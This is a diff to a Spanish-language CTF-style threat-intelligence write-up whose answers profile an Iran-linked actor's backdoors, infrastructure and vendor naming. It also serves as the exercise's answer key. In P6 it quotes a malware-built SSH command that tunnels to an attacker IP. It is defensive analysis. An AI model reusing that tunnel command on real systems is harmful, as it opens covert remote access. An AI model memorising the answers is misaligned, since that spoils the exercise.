@@ -102,7 +102,7 @@ Datos clave de ese análisis estático:
 | 30 | Cambiar intervalo de beacon | 90 | Listar procesos |
 | 36 | Captura de pantalla | 93 | Robar `C:\Windows\debug\NetSetup.log` |
 
-✅ **Respuesta:** `nightledger, sspicli.dll`
+ **Respuesta:** `nightledger, sspicli.dll`
 
 ### P2 — Backdoor anterior con un C2 parecido
 
@@ -114,7 +114,7 @@ Kaspersky compara el parseo de tareas de NightLedger (delimitador `#%%#`) con **
 
 TWOSTROKE es un backdoor C++ con uso intensivo de STL, similitudes de código con **MINIBIKE** y una lista de C2 *hardcodeada* que rota automáticamente por HTTPS/443.
 
-✅ **Respuesta:** `TWOSTROKE, 2025-11-17`
+ **Respuesta:** `TWOSTROKE, 2025-11-17`
 
 ### P3 — Nombres en Palo Alto Networks y Microsoft
 
@@ -124,7 +124,7 @@ Unit 42 rastrea al grupo como **Screening Serpens** (alias UNC1549, Smoke Sandst
 
 <img width="1891" height="915" alt="Unit 42 - Screening Serpens" src="https://github.com/user-attachments/assets/856e9647-8528-4867-9393-ddb704e71b57" />
 
-✅ **Respuesta:** `Screening Serpens, Smoke Sandstorm`
+ **Respuesta:** `Screening Serpens, Smoke Sandstorm`
 
 ### P4 — Nombre de un grupo vinculado pero separado
 
@@ -134,7 +134,7 @@ Group-IB publicó su análisis con el nombre **Tortoiseshell** y lo trata como s
 
 <img width="1118" height="763" alt="Group-IB - perfil de Tortoiseshell" src="https://github.com/user-attachments/assets/bb1e2597-623f-427f-8b3e-176186200eee" />
 
-✅ **Respuesta:** `Tortoiseshell, Crimson Sandstorm`
+ **Respuesta:** `Tortoiseshell, Crimson Sandstorm`
 
 ### P5 — Muestra vinculada a la única IP del informe inicial
 
@@ -152,7 +152,7 @@ La única IP del informe de Kaspersky es `172[.]86[.]98[.]113`. Group-IB, pivota
 | Link time | 19-08-2021 20:29:23 UTC |
 | Tipo | PE32+ DLL x86-64, MSVC 19.29.30140 |
 
-✅ **Respuesta:** `d23c1b7b917f53e4e5a608e9870e574f7461eead277726249c4acf4a2b0bef4b`
+ **Respuesta:** `d23c1b7b917f53e4e5a608e9870e574f7461eead277726249c4acf4a2b0bef4b`
 
 ### P6 — Puerto remoto reenviado
 
@@ -168,7 +168,7 @@ C:\windows\system32\openssh\ssh.exe root@172[.]86[.]98[.]113 -p 443 -i C:\Window
 
 En el pseudocódigo se ve la línea de comandos armada por fragmentos y ejecutada con `CreateProcessA`, resuelto dinámicamente con `LoadLibraryA("kernel32.dll")` + `GetProcAddress`. El ejemplo público anterior de la misma técnica usaba el puerto **1070**.
 
-✅ **Respuesta:** `1081, 1070`
+ **Respuesta:** `1081, 1070`
 
 ### P7 — Numeración del comando `list-directory`
 
@@ -189,7 +189,7 @@ Group-IB encontró una segunda `wtsapi32.dll` muy parecida a TWOSTROKE (SHA-256 
 
 En el informe antiguo de GTIG sobre TWOSTROKE, el mismo comando tiene el ID **7**.
 
-✅ **Respuesta:** `6, 7`
+ **Respuesta:** `6, 7`
 
 ### P8 — Cálculo del Victim ID
 
@@ -212,7 +212,7 @@ print(h[:t] + h[t:][::-1])
 # 16271e43073d60c3d0c304e3f093a093c15330e795
 ```
 
-✅ **Respuesta:** `16271e43073d60c3d0c304e3f093a093c15330e795`
+ **Respuesta:** `16271e43073d60c3d0c304e3f093a093c15330e795`
 
 ### P9 — Host publicado del dominio del túnel
 
@@ -227,7 +227,7 @@ El dominio incrustado en la configuración de **ArcBridge** es `aecert[.]org` (p
 | `locat[.]sbs` | Global Domain Group LLC | 2026-05-18 | Activo, NS Cloudflare |
 | `tiktok-u[.]sbs` | Global Domain Group LLC | 2026-02-26 | Suspendido (client hold) |
 
-✅ **Respuesta:** `185.253.116.81, uae8`
+ **Respuesta:** `185.253.116.81, uae8`
 
 ### P10 — ASN dominante
 
@@ -237,7 +237,7 @@ En la tabla de Group-IB, **AS59711 (HZ)** aloja `uae1–uae3`, `uae5–uae14` (1
 
 <img width="1027" height="503" alt="Tabla de subdominios - ASN" src="https://github.com/user-attachments/assets/98bcaa29-dcdc-4ea5-831b-c41e4d7ff081" />
 
-✅ **Respuesta:** `AS59711, 16`
+ **Respuesta:** `AS59711, 16`
 
 ### P11 — Nodos en el país del grupo de etiquetas más grande
 
@@ -245,7 +245,7 @@ En la tabla de Group-IB, **AS59711 (HZ)** aloja `uae1–uae3`, `uae5–uae14` (1
 
 El grupo más grande es `uae*` (14 nodos), que sugiere **Emiratos Árabes Unidos**. Pero la tabla ubica físicamente en UAE solo **2**: `uae1` (`89.44.80[.]168`) y `uae4` (`95.174.68[.]199`). Los demás están en Arabia Saudita, Rumanía, Francia o sin país asignado. Esto confirma que **la etiqueta de un servidor no prueba la ubicación ni la víctima**.
 
-✅ **Respuesta:** `2`
+ **Respuesta:** `2`
 
 ### P12 — Panel de administración expuesto
 
@@ -255,7 +255,7 @@ El grupo más grande es `uae*` (14 nodos), que sugiere **Emiratos Árabes Unidos
 
 <img width="1080" height="479" alt="Servicios expuestos - uae5 con 3x-ui" src="https://github.com/user-attachments/assets/c36bd96b-adce-4e8c-9604-caaf16096be9" />
 
-✅ **Respuesta:** `3x-ui, 2053`
+ **Respuesta:** `3x-ui, 2053`
 
 ### P13 — Muestras relacionadas con los nodos
 
@@ -265,7 +265,7 @@ Group-IB lo dice de forma explícita: el uso de esta infraestructura **no está 
 
 <img width="1146" height="246" alt="Group-IB - sin muestras relacionadas" src="https://github.com/user-attachments/assets/799a6ecb-0030-476d-bfb9-8d5e3c47804c" />
 
-✅ **Respuesta:** `0`
+ **Respuesta:** `0`
 
 ### P14 — Backdoor con dos nombres públicos
 
@@ -273,7 +273,7 @@ Group-IB lo dice de forma explícita: el uso de esta infraestructura **no está 
 
 Kaspersky relaciona la lógica de proxy de su backdoor interno (*Retrograde*) con la familia que **Check Point** llama **MiniFast** y **Unit 42** llama **MiniUpdate**.
 
-✅ **Respuesta:** `MiniFast, MiniUpdate`
+ **Respuesta:** `MiniFast, MiniUpdate`
 
 ### P15 — Hashes compartidos entre Palo Alto y Check Point
 
@@ -281,7 +281,7 @@ Kaspersky relaciona la lógica de proxy de su backdoor interno (*Retrograde*) co
 
 Normalizando ambas listas a minúsculas y quitando duplicados, la intersección es de **12** hashes. Esto refuerza el aviso del escenario: cuando dos vendors "coinciden", muchas veces están reportando **las mismas muestras**, así que no son fuentes independientes.
 
-✅ **Respuesta:** `12`
+ **Respuesta:** `12`
 
 ### P16 — RAT con bloqueo por fecha
 
@@ -289,7 +289,7 @@ Normalizando ambas listas a minúsculas y quitando duplicados, la intersección 
 
 Unit 42 reporta que al menos una variante se compiló y desplegó con instrucciones de tiempo específicas (T1480, *execution guardrails*). Antes de **2026-03-27 13:30:00 UTC** el RAT no se ejecuta, lo que coincide con la segunda ola de la campaña de finales de marzo de 2026.
 
-✅ **Respuesta:** `2026-03-27 13:30:00`
+ **Respuesta:** `2026-03-27 13:30:00`
 
 ### P17 — Puerto de instancia única derivado del agent ID
 
@@ -297,7 +297,7 @@ Unit 42 reporta que al menos una variante se compiló y desplegó con instruccio
 
 En lugar de un mutex, esa compilación hace *bind* a un puerto local calculado a partir del agent ID para garantizar una sola instancia. Con un ID que empieza por `a3f1`, el puerto resultante es **43953**.
 
-✅ **Respuesta:** `43953`
+ **Respuesta:** `43953`
 
 ### P18 — Handshake inusual compartido
 
@@ -305,7 +305,7 @@ En lugar de un mutex, esa compilación hace *bind* a un puerto local calculado a
 
 La familia **PollCat** comparte con MiniFast/MiniUpdate un handshake atípico: interpreta un **HTTP 404** como conexión exitosa. Para un defensor, eso significa que no se debe descartar tráfico de C2 solo porque las respuestas sean 404.
 
-✅ **Respuesta:** `PollCat, 404`
+ **Respuesta:** `PollCat, 404`
 
 ### P19 — Persistencia del stager
 
@@ -313,7 +313,7 @@ La familia **PollCat** comparte con MiniFast/MiniUpdate un handshake atípico: i
 
 Nextron analizó en un incidente real el stager .NET cargado con **AppDomain hijacking**: un `setup.exe.config` alterado de un componente legítimo de Visual Studio carga `TOTPGuard.dll`. El stager persiste con la tarea programada **`BackupCheck`** y usa el argumento **`doit`** (cadena `$b1 = "doit"` en la regla YARA).
 
-✅ **Respuesta:** `BackupCheck, doit`
+ **Respuesta:** `BackupCheck, doit`
 
 ### P20 — Nombre de empresa en la ruta de compilación
 
@@ -329,7 +329,7 @@ $a3 = "\\AppDomainInjection-metlifeScenario\\TOTP" ascii
 
 El escenario se llama `metlifeScenario`. Que aparezca **MetLife** sugiere que el operador preparó el señuelo imitando a esa empresa.
 
-✅ **Respuesta:** `metlife`
+ **Respuesta:** `metlife`
 
 ## 4. Perfil del actor de amenaza
 
@@ -483,7 +483,7 @@ El hash encontrado en la estación de Karim Adel corresponde a **NightLedger**, 
 
 Más allá de este hash, el equipo debe cazar el resto del toolset (TWOSTROKE, BridgeHead, ArcBridge, el túnel SSH en `wtsapi32.dll`) y la infraestructura derivada de `aecert[.]org`. Las afirmaciones más defendibles son las corroboradas con evidencia primaria (hashes, mutex, URIs, cadena de side-loading); la atribución estatal depende de vendors distintos a Kaspersky.
 
-### ✅ Máquina completada
+###  Máquina completada
 
 <img width="973" height="854" alt="Mirage Kitten completada - edwardpenalo" src="https://github.com/user-attachments/assets/128184d0-823a-460c-99ad-71948e232829" />
 
